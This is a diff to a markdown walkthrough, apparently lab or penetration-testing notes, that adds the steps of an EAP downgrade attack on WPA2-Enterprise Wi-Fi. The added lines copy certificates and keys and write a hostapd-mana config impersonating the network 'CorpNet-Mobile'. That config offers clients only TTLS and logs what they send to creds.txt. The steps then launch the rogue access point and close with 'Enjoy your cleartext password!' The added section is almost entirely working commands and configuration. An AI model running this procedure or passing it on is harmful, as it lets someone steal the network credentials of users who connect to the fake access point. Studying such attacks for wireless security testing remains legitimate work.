@@ -42,4 +42,49 @@ Check for a name in the Probes column with no access point broadcasting.
 
     sudo airodump-ng -c TARGET_CHANNEL_NUM wlan0mon
 
-### 2) Offer the weaker method
+### 2) Offer the weaker method (Create an EAP user file that offers TTLS and nothing else)
+
+Create directory
+
+    mkdir -p /tmp/downgrade && cd /tmp/downgrade
+
+Gather certificate files
+
+    sudo cp /home/user/ca.crt /home/user/server.crt /home/user/server.key .
+    sudo cp /etc/hostapd-wpe/certs/dh dh.pem
+
+Create mana.conf file
+
+    interface=wlan1
+    ssid=CorpNet-Mobile
+    channel=44
+    hw_mode=a
+    wpa=2
+    wpa_key_mgmt=WPA-EAP
+    rsn_pairwise=CCMP
+    ieee8021x=1
+    eap_server=1
+    eap_user_file=/tmp/downgrade/eap_user
+    ca_cert=/tmp/downgrade/ca.crt
+    server_cert=/tmp/downgrade/server.crt
+    private_key=/tmp/downgrade/server.key
+    dh_file=/tmp/downgrade/dh.pem
+    mana_wpe=1
+    mana_credout=/tmp/downgrade/creds.txt
+
+Then,
+
+    printf '*\tTTLS\n' > eap_user
+    cat eap_user
+
+### 3) Reset interface
+
+    sudo ip link set wlan1 down
+    sudo iw dev wlan1 set type managed
+    sudo ip link set wlan1 up
+
+### 4) Start rogue and wait for client to arrive
+
+    sudo /usr/bin/hostapd /tmp/downgrade/mana.conf
+
+Enjoy your cleartext password!
